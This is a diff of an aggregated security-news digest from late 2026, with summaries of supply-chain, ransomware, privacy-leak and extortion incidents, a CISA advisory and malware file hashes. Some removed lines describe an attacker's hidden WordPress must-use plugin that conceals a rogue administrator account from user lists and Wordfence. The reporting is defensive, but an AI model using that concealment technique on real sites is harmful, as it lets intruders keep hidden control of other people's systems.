-Write a must-use plugin to the "wp-content/mu-plugins/" directory with legitimate-sounding names matching the pattern "wp-content/mu-plugins/<name>-<6 hex>.php," where <name> is one of class-wp-query-filter, wp-session-handler, class-wp-cache, or wp-core-utils. The plugin is designed to remove the account from every user query, lower the user count by one, and remove the account from Wordfence's stored administrator list.
-
-"The attackers did not need access to the victim websites to deliver the malicious notifications," Wordfence said. "We observed attacker-controlled records with consecutive IDs (88002 and 88003) on two vendor-operated feeds, kubiobuilder.com and extendthemes.com. This shows control of the feed content; it does not establish whether either server, a shared account, or another publishing path was compromised."
-
-Site administrators who run any of the above plugins are advised to check for suspicious administrator accounts or unexpected files. If signs of compromise are detected, it's essential to remove the rogue accounts, fake plugin, and the malicious must-use plugin, and then rotate all administrator passwords and invalidate active sessions.
-
-"This incident shows how a vendor's promotional data channel can be turned into a malware delivery mechanism," Thomas said. "The initial delivery required no change to the affected plugin's files and no plugin update, so file integrity monitoring of that plugin alone would not detect the poisoned feed."
 
 ### [One Breach, Two Victims: Emperador Ransomware Group Pivots to Sister Company](https://www.security.com/threat-intelligence/emperador-ransomware-pivots-affiliate)
 2026-12-09 · Broadcom/Symantec Blog · Broadcom / Symantec
@@ -14540,46 +16208,6 @@ Manipulating AI memory for profit: The rise of AI Recommendation Poisoning | Mic
 Defending the inbox against prompt injection attacks | Microsoft Defender for Office 365 Blog – feature announcement introducing prompt injection protection in Microsoft Defender for Office 365.
 
 The post ClickFix campaign targets crypto users with AI coding agent appeared first on Microsoft Security Blog.
-
-### [CyberheistNews Vol 16 #48 Protect Against Copy-and-Paste Attacks with ClickFix Simulations](https://blog.knowbe4.com/cyberheistnews-vol-16-48-protect-against-copy-and-paste-attacks-with-clickfix-simulations)
-2026-12-08 · KnowBe4 Blog
-Evidence: first-party · 10 sources · full text
-
-> In this KnowBe4 Threat Labs analysis, we look at how phishing aimed at the education sector follows the academic calendar, which lures appear most often, and how individual...
-
-Open Campus, Open Inbox: Why Attackers Target the Education Sector
-
-Thinking back to your days at a school, college, or university, students, faculty, and staff often share networks, devices, and accounts across sites.
-
-That openness is part of how schools, colleges, and universities work. It also gives attackers more places to knock.
-
-In this KnowBe4 Threat Labs analysis, we look at how phishing aimed at the education sector follows the academic calendar, which lures appear most often, and how individual campaigns unfold from the first email to the final payoff.
-
-KnowBe4's Phishing Threat Trends Report, Vol. 8 (October 2026), covers this period. It recorded a surge in phishing after the summer holidays, with education heavily targeted in September. The report also noted that government impersonations were up 18% in September, with student loan notifications a key theme, and that impersonations of IT teams were up 16%.
-
-The data covers seven months, April through October 2026. It comes from phishing emails detected by KnowBe4 Inbound Threat Detection & Response (formerly Defend) and KnowBe4 Remediation & Response (formerly PhishER Plus) at schools, colleges, and universities, where it works as a layer behind built-in email filtering.
-
-Key Findings
-
-Volume peaks when school terms starts. Monthly phishing email counts rose about 208% from June to August and stayed near that level in September. In October the count fell about 30% from September but remained more than double June's level. Part of the rise reflects institutions added to the dataset during the period.
-
-Overall email volume climbs with the calendar. The number of emails arriving at institutions rose about 46% from July to September, which helps explain part of the rise in phishing counts.
-
-The education sector sees a higher share of advance-fee scams than other sectors. An advance-fee lure appears in 4.6% of the typical institution's phishing emails, against 3.2% across all sectors. That 44% gap is the largest of any technique we measured.
-
-Business email compromise (BEC) is the most common type. It appeared in 41.2% of phishing emails at the typical institution, followed by social engineering at 32.4%. One email can carry several types.
-
-Impersonation of individuals runs higher in education. Phishing attacks targeting education are 42% more likely to impersonate a specific colleague or administrator than across all sectors.
-
-Every campaign we examined ends in one of three outcomes: access to a device, stolen logins or personal data, or a payment.
-
-Blog post with links:https://blog.knowbe4.com/attackers-target-education-sector-phishing
-
-Let's stay safe out there.
-
-Warm regards,Stu Sjouwerman, SACPExecutive ChairmanKnowBe4, Inc.
-
-PS: Watch: "KnowBe4 Defend & Prevent: AI-Powered Email & Teams Security for Microsoft 365":https://youtu.be/YtxwNmKaxiE?is=7k2wlew5Bwd4YWZL
 
 ### [LawfulRAT macOS Malware Runs Hidden Browser to Hijack Sessions](https://www.infosecurity-magazine.com/news/lawfulrat-mac-malware-hidden/)
 2026-12-08 · Infosecurity Magazine
@@ -18153,64 +19781,6 @@ Researchers have documented KmeX, a large-scale intrusion campaign affecting at 
 
 The post 7th December– Threat Intelligence Report appeared first on Check Point Research.
 
-### [Your bank may have sent your SSN to Reddit and X](https://www.malwarebytes.com/blog/privacy/2026/12/your-bank-may-have-sent-your-ssn-to-reddit-and-x)
-2026-12-07 · Malwarebytes Labs
-Evidence: first-party · single source · full text
-
-> Researchers at Melurna found that tracking code on the websites of eight US banks and credit unions sent hashed versions of personal data to X, Reddit, and another web analytics...
-
-.kadence-column495542_74af3a-50 > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column495542_74af3a-50 > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column495542_74af3a-50 > .kt-inside-inner-col{flex-direction:column;}.kadence-column495542_74af3a-50 > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column495542_74af3a-50 > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column495542_74af3a-50 > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column495542_74af3a-50{position:relative;}@media all and (max-width: 1024px){.kadence-column495542_74af3a-50 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column495542_74af3a-50 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
-
-In this article
-
-Ad trackers on eight banks’ and credit unions’ websites sent hashed Social Security numbers from unfinished applications
-
-Ad platforms can use hashed data to link an application to a person
-
-If you’re worried your SSN was exposed, a free credit freeze can help protect you from new-account fraud
-
-Applying for a bank account online means handing over a lot: your name, email address, phone number, and Social Security number (SSN). You’d expect that to stay between you and the bank. Researchers at Melurna found that tracking code on the websites of eight US banks and credit unions sent hashed versions of personal data to X, Reddit, and another web analytics company called Acoustic.
-
-The researchers watched what their browsers sent over the internet as they filled out online applications. At one well-known bank, the browser sent X hashes of the first name, last name, email address, and SSN. At seven other banks and credit unions, the data went to Reddit.
-
-Across those forms, the researchers saw hashes of email addresses, phone numbers, SSNs, driver’s license numbers, passport numbers, and military ID numbers—even when the applicant didn’t complete or submit the online form. Some forms also sent hashes of the account and routing numbers for the accounts applicants planned to use for their opening deposits.
-
-The culprit: the use of third-party trackers and data collectors.
-
-Safer. Cleaner. Ad-free browsing.
-
-INSTALL BROWSER GUARD
-
-The researchers notified all eight institutions and said only one took action to remove the tracking code. The researchers also stress that they could verify what left their browsers, but not whether X or Reddit linked those visits to individual accounts.
-
-Reddit told TechCrunch that it prohibits advertisers from sending sensitive information through its tracking tools and that the data it collects is hashed. TechCrunch said X and Acoustic didn’t respond to requests for comment.
-
-A hash function turns data into a fixed-length string. The same input gives the same result when you use the same hash function. That makes hashes useful for storing or matching data without storing it in plain text. As the Federal Trade Commission (FTC) explains, those matches can still identify people. While hashing might obscure how a user identifier appears, the same hash can help link activity to the same person or device over time.
-
-If you used the same email address for your X or Reddit account, the platform could hash the address it already holds and compare it with the incoming hash. A match could link your application activity to your profile.
-
-SSNs are especially easy to guess because there are only about a billion possible nine-digit combinations. A computer can hash those combinations and look for a match.
-
-How to stay safe
-
-Someone who gets hold of your SSN can use it for identity theft, and it can’t be changed easily.
-
-TechCrunch named two of the eight institutions:
-
-Northwest Bank, based in Pennsylvania sent hashed data to Reddit. The bank said it paused the marketing campaign after the researchers contacted it.
-
-CIT Bank, owned by First Citizens, sent data to X and the analytics company Acoustic, according to the researchers. TechCrunch independently confirmed that CIT Bank’s form sent a test SSN hash to X.
-
-If you’re worried about a form you filled out, ask the bank in writing what application data it shared and with whom. Consider a credit freeze if you’ve entered an SSN on a form you now distrust.
-
-Use a tracker-blocking browser extension or a browser with strong tracking protection when you fill out financial forms. But be aware that data the bank sends directly from its own servers is outside your browser’s control.
-
-Hashing is a useful tool, but calling the data “hashed” doesn’t make it private. Banks that use advertising trackers on application pages need to check what those trackers collect.
-
-Browse like no one’s watching.
-
-Malwarebytes Privacy VPN encrypts your connection and never logs what you do, so the next story you read doesn’t have to feel personal. Try it free →
-
 ### [LG battery biz pulls plug on factories worldwide after cyberattack](https://www.theregister.com/cyber-crime/2026/12/07/lg-battery-biz-pulls-plug-on-factories-worldwide-after-cyberattack/5314932)
 2026-12-07 · The Register Security
 Evidence: press · single source · full text
@@ -18218,64 +19788,6 @@ Evidence: press · single source · full text
 > South Korean battery giant LG Energy Solution has hit the brakes on production at all 15 of its manufacturing facilities worldwide following a cyberattack
 
 South Korean battery giant LG Energy Solution has hit the brakes on production at all 15 of its manufacturing facilities worldwide following a cyberattack. The Tesla and General Motors supplier said it detected an external attack on its computer systems early Sunday morning and promptly pulled the plug on its networks to prevent the intrusion from spreading. "As of 3:00 PM today (Dec. 7 Korea Standard Time), seven of our 15 global production facilities have completed system inspection and resumed production," an LG Energy Solution spokesperson told The Register. "The remaining facilities are expected to resume production in phases following safety checks, and we will provide an update on the timing of full resumption once it is confirmed." LG Energy Solution, which manufactures batteries in South Korea, the US, Canada, Poland, and China, hasn't disclosed which factories remain out of action or when it expects to have its entire manufacturing operation back online. Local media reports suggest ransomware is to blame, although the battery biz has yet to confirm this publicly. The company did not respond to specific questions about the nature of the attack or whether any customer deliveries are affected. In a regulatory filing on Monday, LG Energy Solution said it was still assessing the financial impact of the shutdown. Its South Korean entity alone generated 7.66 trillion won ($5.8 billion) in revenue last year, accounting for 32.4 percent of the battery maker's global revenue. The security snafu may extend well beyond LG's battery business, however. LG CNS, the conglomerate's IT services and cloud computing arm, disclosed on Monday that it too had detected signs of a suspected intrusion on Sunday, this time involving virtual desktop infrastructure (VDI) it operates on behalf of several LG subsidiaries. The IT outfit subsequently blocked access to the affected systems, leaving employees at some LG companies temporarily unable to access their cloud-hosted desktops. In a statement reported by Yonhap, LG CNS said some of those systems had since been restored and it had yet to uncover evidence that personal or customer information was stolen. LG hasn't said whether the same attackers were behind both incidents, nor has either business disclosed how its systems were breached. The battery maker shut down its own networks to contain the attack, and there's no evidence that the crooks had access to the factory floor equipment. South Korea's Ministry of Science and Information and Communication Technology has launched an investigation into both incidents, having received reports from the companies via the Korea Internet and Security Agency (KISA). The cybercrime arm of the Korean National Police Agency is also looking into the intrusion, including whether other businesses under the LG umbrella have been compromised. "We are continuing to work closely with relevant authorities to investigate the precise circumstances surrounding the incident and the extent of the impact," LG Energy Solution told The Register. "We are maintaining round-the-clock emergency response operations and will make every effort to minimize the impact on our customers and business partners." The question for the likes of Tesla and GM is how long the battery maker can keep its customers supplied while more than half of its factories are sitting idle. ®
-
-### [Hackers claim they leaked Liberty Mutual customers’ home photos](https://www.malwarebytes.com/blog/data-breaches/2026/12/hackers-claim-they-leaked-liberty-mutual-customers-home-photos)
-2026-12-07 · Malwarebytes Labs
-Evidence: first-party · single source · full text
-
-> Redwire claims companies that pay will receive deletion logs containing SHA-256 hashes and timestamps, a vulnerability report detailing how the hackers gained access, and, if...
-
-.kadence-column495527_62894e-d3 > .kt-inside-inner-col{padding-top:20px;padding-right:20px;padding-bottom:10px;padding-left:20px;}.kadence-column495527_62894e-d3 > .kt-inside-inner-col{column-gap:var(--global-kb-gap-sm, 1rem);}.kadence-column495527_62894e-d3 > .kt-inside-inner-col{flex-direction:column;}.kadence-column495527_62894e-d3 > .kt-inside-inner-col > .aligncenter{width:100%;}.kadence-column495527_62894e-d3 > .kt-inside-inner-col{background-color:rgba(255, 229, 229, 0.83);}.kadence-column495527_62894e-d3 > .kt-inside-inner-col:before{opacity:0.3;}.kadence-column495527_62894e-d3{position:relative;}@media all and (max-width: 1024px){.kadence-column495527_62894e-d3 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}@media all and (max-width: 767px){.kadence-column495527_62894e-d3 > .kt-inside-inner-col{flex-direction:column;justify-content:center;}}
-
-In this article
-
-Redwire emailed some Liberty Mutual customers claiming it leaked their insurance records and home photos
-
-You may be affected if you submitted claim photos through Liberty Mutual’s app
-
-If you get one of these emails, don’t reply, click links, or download files
-
-Extortion group Redwire is emailing Liberty Mutual customers directly, claiming it leaked their home insurance records and photos of their homes.
-
-Liberty Mutual confirmed it’s investigating a security incident involving a third-party vendor. It hasn’t confirmed what was taken or how many people are affected.
-
-Last week, we reported that the group sent similar emails to patients of mental health provider LifeStance.
-
-Liberty Mutual told BleepingComputer that the vendor handles photo uploads for homeowners’ insurance claims in its mobile app. The company says the incident is limited to customers who used that service to submit photos. Photos sent by text or email were unaffected. There was no operational impact on its systems, and it has suspended access to the vendor’s service in the app.
-
-Redwire claims the stolen records contain names, home addresses, property details and conditions, and claim information. They group also claims it stole photos of home interiors, exteriors, and roofs taken during the home-scan process.
-
-Liberty Mutual Insurance Company is a US-based diversified global insurer. It offers a wide range of insurance products around the world.
-
-Redwire is a relatively new group. It has named four organizations on its leak site, including Liberty Mutual and LifeStance.
-
-Screenshot taken at the time of writing
-
-“Today we are leaking the following data (47 GB compressed):
-
-165,014 insurance project records with customer names, home addresses, property details, conditions, and claim information
-
-257,063 customer home photos, interiors, exteriors, roofs, and property documentation.”
-
-An earlier listing gave Liberty Mutual 48 hours to contact the group. Redwire claims it had already contacted the insurer privately and received no response.
-
-Redwire claims companies that pay will receive deletion logs containing SHA-256 hashes and timestamps, a vulnerability report detailing how the hackers gained access, and, if needed, a copy of the stolen data.
-
-The emails seen by BleepingComputer direct customers to the leak site without demanding payment. Emailing customers directly appears to be another way to put pressure on the insurer.
-
-How to stay safe
-
-We suggest checking Liberty Mutual’s website for updates and being skeptical of messages that appear to come from the company. Look for unfamiliar sender addresses or strange links, and be especially wary of urgent requests for money or personal information.
-
-A few other things to keep in mind:
-
-Treat any email about this breach carefully. Don’t reply, click links, or download files. Go directly to Liberty Mutual’s official website or app for updates.
-
-Watch for targeted phishing. If the data was leaked as Redwire claims, scammers could use details about your home or insurance claim to make their messages more convincing.
-
-Consider setting up identity and credit monitoring. Identity monitoring can alert you if it finds your personal information online. Credit monitoring can alert you to changes on your credit report, such as a new account you don’t recognize.
-
-Let’s face it, an incognito window can only do so much. Breaches, dark web trading, credit fraud. Malwarebytes Identity Theft Protection monitors for all of it, alerts you fast, and comes with identity theft insurance.
 
 ### [LLM-Assisted Campaign Against Apereo CAS Demonstrates Iterative AI Capabilities](https://www.crowdstrike.com/en-us/blog/crowdstrike-observed-llm-assisted-campaign-against-apereo-cas/)
 2026-12-07 · CrowdStrike Blog · CrowdStrike
@@ -18404,6 +19916,10 @@ SEE EVO IN ACTION
 Secure AI adoption at scale with Evo
 
 Get a suite of agent-native security solutions that secure, protect, and govern AI-driven development across three loops: the code artifact, the AI workforce, and the AI applications teams build.
+
+### [India’s 2027 cybersecurity alert: Why bigger budgets may not be enough to stop AI attacks](https://news.google.com/rss/articles/CBMi2gFBVV95cUxOVG5oZGVSRTdteXpwampiMUlQRnFQbm1wU2ZZQ0tMdEIxbXZ4ZzdSMHJHc1V3Z0NscGw5NHhObThvaVgxanRPQU90eEVlTWY5RHIwNUNJX3ZwbXd5Zk96aERJZ1hYSEtFZG5uVFMwV21GeGpQU3A2c2dEaF83bXM0NFdncUEwWHk3emxmT2xCdHlsaHowU1J2Ym01ZFBMaEhad0Z5ZlF4MkdyX0drSE16N0pWOFhVbkgwUGVMVHBjVndITFlHSHEyTGpGMHJjN1pLTHhuRUhCUXVYQQ?oc=5)
+2026-12-07 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
 
 ### [Age of Entitlement: Securing Entra's access packages](https://securitylabs.datadoghq.com/articles/entra-access-packages-part-3-security/)
 2026-12-07 · Datadog Security Labs · Microsoft Security
@@ -25687,6 +27203,10 @@ The Open tuning request? button still exists and is useful when an analyst catch
 
 My next post takes this a step further and covers a separate workflow that automatically opens GitHub issues for every rule that the digest flags, each prefilled with recommended tuning actions.
 
+### [Accenture, Foxconn confirm breaches after ransomware groups claim attacks](https://news.google.com/rss/articles/CBMiakFVX3lxTFBRbGJIb0MxNGx6VUtUUGFlR1QyY0VIdlE0ejY1NWFWd3lZU2pNa2lzVXJuUFVKRDV0QWtJV2cwVUp6M1hCc1M0VVBNajRpMDBYbm41NVk4ajMtYWNETmlFX0luZ3U4LUFtX2c?oc=5)
+2026-12-02 · Google News: Accenture · Accenture
+Evidence: aggregator · aggregator only · no text
+
 ### [Deloitte Accuses Contractor of Stealing AI Trade Secrets](https://news.google.com/rss/articles/CBMiiAFBVV95cUxOMTBVUzNHZjh6WmREUFBDNHFRSWtOUzhiQ3BuT0h5eXBBM3p1MXdlOXV3cFNWaVZTY0pHTUVSZThKVmprR0hRdVd5cVdmakhULXZJT3RPb1IyY3lMdnFNRTVWaXRFVjVLTS1CVDRlZlhlby1rQUJrMUV4OS00MHZDUXRmakZGSkda?oc=5)
 2026-12-02 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
@@ -29269,78 +30789,6 @@ Delinea Platform Powered by Delinea Iris AI
 
 Reduce risk across human and machine identities with intelligent, centralized authorization.
 
-### [Defending Against Malicious Use of Agentic Offensive Frameworks](https://www.cisa.gov/news-events/alerts/2026/11/30/defending-against-malicious-use-agentic-offensive-frameworks)
-2026-11-30 · CISA Advisories
-Evidence: first-party · single source · full text
-
-> Instead, AOFs enable cyber threat actors to operate at a greater speed and scale, increasing both the number of organizations targeted and the variety of attack paths pursued
-
-Purpose
-
-CISA has observed cyber threat actors using agentic offensive frameworks (AOFs), such as ARTEX, Cairn, PentAGI, HexStrike, and Cyber Strike AI, to increase the speed and scale of intrusions relative to traditional offensive cyber campaigns. AOFs are large language model (LLM)-driven offensive frameworks that use super intelligence (SI) agents to automate stages of offensive cyber activities.
-
-As of November 2026, CISA has observed and responded to numerous incidents involving AOFs in the United States across Federal Civilian Executive Branch (FCEB) agencies; state, local, tribal, and territorial (SLTT) governments; and critical infrastructure organizations.
-
-Actions to Take
-
-AOFs do not change the tactics, techniques, and procedures (TTPs) cyber threat actors use or the vulnerabilities they target. Instead, AOFs enable cyber threat actors to operate at a greater speed and scale, increasing both the number of organizations targeted and the variety of attack paths pursued. Organizations should continue to apply defense-in-depth principles, which are even more important as cyber threat actors expand their reach. CISA urges organizations to immediately take the following actions to help defend their networks:
-
-Reduce Exposure
-
-Limit internet-facing assets. Implement compensating controls where it is not feasible to remove internet exposure. See CISA’s Internet Exposure Reduction Guidance.
-
-Implement effective patch management. Apply security updates promptly and prioritize the highest-risk vulnerabilities. If patching is not immediately feasible, consider removing the asset or implementing compensating controls.
-
-For a framework to prioritize remediation, see CISA’s Binding Operational Directive (BOD) 26-04 and associated implementation guidance.
-
-Adopt phishing-resistant multifactor authentication (MFA) and eliminate legacy authentication methods.
-
-Use principles of least privilege. Verify that accounts, roles, and processes operate with the minimum permissions necessary.
-
-Give public-facing appliances and service principals access only to the internal resources they need to perform their assigned functions.
-
-Segment networks. Implement physical or logical boundaries within networks to limit the impact of compromise.
-
-Enhance Detection Capabilities
-
-Collect and offload logs. Centralize security and operational logs in a separate security information and event management (SIEM) platform that network defenders monitor and protect from tampering.
-
-Improve detections for automated intrusions. Monitor for high-volume bursts of activity and disabled security tools consistent with AOF-enabled compromise.
-
-Examine outgoing network traffic for activity that deviates from a system’s normal operations as AOFs may connect to external services while exploiting vulnerabilities or exfiltrating data.
-
-Develop and Practice Incident Response Plans
-
-Create and rehearse incident response plans. Develop and regularly exercise incident response playbooks for AOF-enabled incidents, including public-facing exploitation, identity compromise, API authorization abuse, and exposure of secrets or credentials.
-
-Identify system owners. Designate authorized users to perform preapproved and tested containment actions during an incident.
-
-Practice forensic collection procedures. Ensure teams can rapidly preserve forensic evidence across major enterprise platforms. Validate processes for collecting support bundles, disk images, files, and memory captures.
-
-Resources
-
-CISA urges network defenders to review the following resources and apply necessary updates:
-
-FBI Flash: Threat Overview of ARTEX Autonomous Penetration Testing Framework
-
-Canadian Centre for Cyber Security (Cyber Centre) Cybersecurity Advisory: Cyber threat actors increasingly use automated and ai-enabled tools in cyber attacks
-
-United Kingdom National Cyber Security Centre’s (NCSC-UK) Alert: Familiar weaknesses, exploited faster: defending against agentic cyber attacks
-
-Google blog: ARTEX and Friends: Enter Agentic Offensive Frameworks
-
-Microsoft blog: ARTEX abuse expands as cybercriminals target financial sector
-
-CISA, FBI, and international partners guidance: Communicating Under Pressure: Best Practices for Service Providers
-
-Disclaimer
-
-The information in this report is being provided “as is” for informational purposes only. CISA does not endorse any commercial entity, product, company, or service, including any entities, products, or services linked within this document. Any reference to specific commercial entities, products, processes, or services by service mark, trademark, manufacturer, or otherwise, does not constitute or imply endorsement, recommendation, or favoring by CISA.
-
-Acknowledgements
-
-The Canadian Centre for Cyber Security (Cyber Centre) contributed to this Alert.
-
 ### [AI-Linked Attack on College Board Disrupts Financial Aid Applications](https://www.infosecurity-magazine.com/news/ai-attack-college-board-financial/)
 2026-11-30 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -30298,6 +31746,10 @@ On November 21, it was reported that the HBHC group published the stolen data on
 HBHC is an emerging cybercriminal group, with its first victim published on November 19 on its data leak site.
 
 The FIFA incident comes a few days after Spain’s top professional football league LaLiga revealed a data breach which resulted in the compromise of fans’ personal data.
+
+### [Ransomware Attacks Spike 23% in October with Recovery Taking Weeks](https://news.google.com/rss/articles/CBMihgFBVV95cUxPNnRfenpseEhzb3lQa19FOThBLXlZclpfcS1qZnp1YjJHeUV6d2tiNFpvZnJnWkFUWFpYQkRUOUkzLWVIWW1KLWpQN2pRWlpPNno2eFRreldrUm9WaVVfZFRMdFhaYjhOdW5CXzRqanBHTk1lSlBRUGw3Q1hMQkRfQ1kyTVBJZw?oc=5)
+2026-11-27 · Google News: NCC Group · NCC Group
+Evidence: aggregator · aggregator only · no text
 
 ### [Taking the bait out of phishing.](https://thecyberwire.com/podcasts/only-malware-in-the-building/29/notes)
 2026-11-27 · CyberWire Daily
@@ -31399,6 +32851,10 @@ Triada detection in Kaspersky Scan Engine
 
 ### [Fake Minecraft Mod Steals Players' Session Tokens and Deploys Python Infostealer](https://news.google.com/rss/articles/CBMiYEFVX3lxTE12ZzcyZnJrbG9aei1YcEl6YU9NMkZKVXRoOC1ZQkFDTjQ0S0hvSHJ2Qy00cE5WWDRieEUyaEc1VFVZZ25qYXFSYlRnMW11SkRnUmZvMFNTbGpfTmJPeXU1MdIBZkFVX3lxTE5aUDlfeWZWV3NoV0hoemEwal95OGMzVFlFWjFkbjRHWjBTbGkzMXRSTzRpWVJET1J5My04NlVldEdDVzFRQkpzZV91dDZiMk9oR1l0U3A0b1ZXQUE5cUp4NWNhbUJRZw?oc=5)
 2026-11-25 · Google News: SonicWall · SonicWall
+Evidence: aggregator · aggregator only · no text
+
+### [Beyond vendor due diligence: building operational resilience across supply chains | EY - US](https://news.google.com/rss/articles/CBMirgFBVV95cUxOdHVTd0lnQlJpRHhjd29WZGVod2gycVV0dEg0Q19HeGZ5aFFaVTdGUkJzbkRRRktLYWdDOHc2X0Z3V0k3RWg2MDNxSDVhYml2aDVHSXFvM3pKeDRzQUN5b3kxenFKLXFKeXdETU42ZGZQUWluc0NINHRPV3Y3VDhlR01rQUFiYkV1XzlKcDFZcHRDQVQ5Ylh4UkRkYnAyV2xIT2t1MllRWmQ0clFjb1E?oc=5)
+2026-11-25 · Google News: EY · EY
 Evidence: aggregator · aggregator only · no text
 
 ### [Risky Bulletin: Hackers breach CIA OSINT system](https://risky.biz/RBNEWS638/)
@@ -33013,10 +34469,6 @@ Will we know when that code changes? Can you see changes to a tool that runs on 
 
 ### [Rapid7: How NEXT Data Breach Exposes Retail Supplier Risk](https://news.google.com/rss/articles/CBMiiwFBVV95cUxPRmUzSmRwemFaZnpnRXJ6dUdid0w1dkdTUFJNWHVwNTktVlVFTjNtZ19rOW05cU84emF0bmJnTTd1cW4zQVJaZm1RbDRIbnNsYWFtQWF4bWFJdXZyTzkzX1dBRVgyN1VtemhqUmFaM3FFdWd4TWFQdEl6OElmRGJvckNlYTZNUVQ1NWZr?oc=5)
 2026-11-24 · Google News: SonicWall · Rapid7
-Evidence: aggregator · aggregator only · no text
-
-### [Hackers claim major research firm, leaking Roblox and KPMG details](https://news.google.com/rss/articles/CBMieEFVX3lxTFBBNWxIb2FZX3Npd3o1a3RkYVNoQXo5RXYwSWxPWXhPemNsdjhmMDRuUmRBQTFLMmY1d0ZKQnRlaVhoWXB6aHpmTzJ5YjljaEZwUTJhWm5TMzR4OGI2NjhGOHZMS0lKaTAzZGVDaGhEODMyNjh3NHdDMA?oc=5)
-2026-11-24 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
 ### [The Next Cyberattack Won’t Wait. Are You Ready?](https://cofense.com/blog/the-next-cyberattack-won-t-wait-are-you-ready)
@@ -36913,6 +38365,10 @@ Evidence: aggregator · aggregator only · no text
 2026-11-20 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
+### [Unpacking KPMG Canada’s cybersecurity breach](https://news.google.com/rss/articles/CBMiqwFBVV95cUxNdWVvVXVrNDh0SElxeVNKczgyNElrazZLNVowaVFFa3Q0enE3emFhLTZhT3RNUFAtUk9QSTNKSEljVS1KLUdyZXRpbHozdlgyZHgzX0xYZ0ZfOEdORzRNNzNqdXExMXRTT19iemZMLUotcE5JMmxjNWVyTG11V2dlN0E4UnVDNlVSd3RUYlJDckRvZHFraHlTamxQUUkzeFRvZTBQZ19xSnFJSlE?oc=5)
+2026-11-20 · Google News: KPMG · KPMG
+Evidence: aggregator · aggregator only · no text
+
 ### [AI Joins the Industrial Attack Workflow](https://www.recordedfuture.com/blog/ai-industrial-attack-workflow)
 2026-11-20 · Recorded Future · Recorded Future
 Evidence: first-party · single source · full text
@@ -37024,7 +38480,7 @@ SHA256: 73a25ff8893260418c2271b863c567e40e842adbab3c57023cb72de590ea377d MD5: 0c
 SHA256: 985c3972712218c62d2418b41056dba5fe883ca5104d8ec12041f8611db344f9 MD5: 485055033bcddfde56325c0d2feea4f2 Talos Rep: https://talosintelligence.com/talos_file_reputation?s=985c3972712218c62d2418b41056dba5fe883ca5104d8ec12041f8611db344f9 Example Filename: 485055033bcddfde56325c0d2feea4f2.exe Detection Name: W32.985C397271-95.SBX.TG
 
 ### [Internet traffic and attacks during the 2026 U.S. midterm elections](https://blog.cloudflare.com/internet-traffic-2026-us-election/)
-2026-11-19 · Cloudflare Security · Cloudflare
+2026-11-19 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States
@@ -37855,14 +39311,6 @@ They include Burger King (11 million customers), car rental company Times Car (6
 
 In October, GMO, a virtual desktop company popular with foreign-exchange traders told customers to disconnect their machines from the internet after being breached by ransomware actors.
 
-### [Nvidia adds possible hack to list of very bad things under investigation](https://news.google.com/rss/articles/CBMixwFBVV95cUxNNU9MNVdxOXpUZnFXMEhvbklsSXNyRlNfNXJGREp0N0JDZVlvUVVuZkMxbzEwc1g5c0RkTHQ2U2lFRHNYeGFvdEtGMnhRUWl5ZS1GX3pWTG5JNFBlM2VBYzVGSFlJZTMxOUV3RGNaZjU0d2pqSDhZUkY2aUhOQlUxSENXaXg5cTZUYkhWM0dMRlc1QWt1Q2JDLXhpT2ZxX0VaVmp5ZzZpVFRwSE45aDFLV3JuTW9QbHdYZGFlQk83UU44R3JuZTNF?oc=5)
-2026-11-19 · Google News: Trellix · Trellix
-Evidence: aggregator · single source · no text
-
-### [Nvidia Probes Possible Third-Party Breach as Ransomware Gang Sets Nov. 28 Leak Deadline](https://news.google.com/rss/articles/CBMidkFVX3lxTE9JWGU1LTEzNUFzOHVBQmhsckxWYzdyM19nMjlnbVRRRFV1T2JuTldFOUZvZE1tQW5SMzZUU2lZN0taRk9sT181eTZVcFAxUzk2M2V2NHN0Q2xnaDBWNVZKUUJqeTdJWDlQcjlhTm1TWWtWQjB0Mmc?oc=5)
-2026-11-19 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
 ### [My IoT devices are no longer supported – is my smart home safe?](https://www.welivesecurity.com/en/internet-of-things/iot-devices-no-longer-supported-smart-home-safe/)
 2026-11-19 · ESET WeLiveSecurity · ESET
 Evidence: first-party · single source · full text
@@ -37943,6 +39391,14 @@ Are no-name Android TV boxes safe?
 
 Many aren’t. They’re more likely to contain insecure services/apps, pre-installed malware or outdated operating systems that are exposed to exploitation.
 
+### [Nvidia adds possible hack to list of very bad things under investigation](https://news.google.com/rss/articles/CBMixwFBVV95cUxNNU9MNVdxOXpUZnFXMEhvbklsSXNyRlNfNXJGREp0N0JDZVlvUVVuZkMxbzEwc1g5c0RkTHQ2U2lFRHNYeGFvdEtGMnhRUWl5ZS1GX3pWTG5JNFBlM2VBYzVGSFlJZTMxOUV3RGNaZjU0d2pqSDhZUkY2aUhOQlUxSENXaXg5cTZUYkhWM0dMRlc1QWt1Q2JDLXhpT2ZxX0VaVmp5ZzZpVFRwSE45aDFLV3JuTW9QbHdYZGFlQk83UU44R3JuZTNF?oc=5)
+2026-11-19 · Google News: Trellix · Trellix
+Evidence: aggregator · single source · no text
+
+### [Nvidia Probes Possible Third-Party Breach as Ransomware Gang Sets Nov. 28 Leak Deadline](https://news.google.com/rss/articles/CBMidkFVX3lxTE9JWGU1LTEzNUFzOHVBQmhsckxWYzdyM19nMjlnbVRRRFV1T2JuTldFOUZvZE1tQW5SMzZUU2lZN0taRk9sT181eTZVcFAxUzk2M2V2NHN0Q2xnaDBWNVZKUUJqeTdJWDlQcjlhTm1TWWtWQjB0Mmc?oc=5)
+2026-11-19 · Google News: Trellix · Trellix
+Evidence: aggregator · aggregator only · no text
+
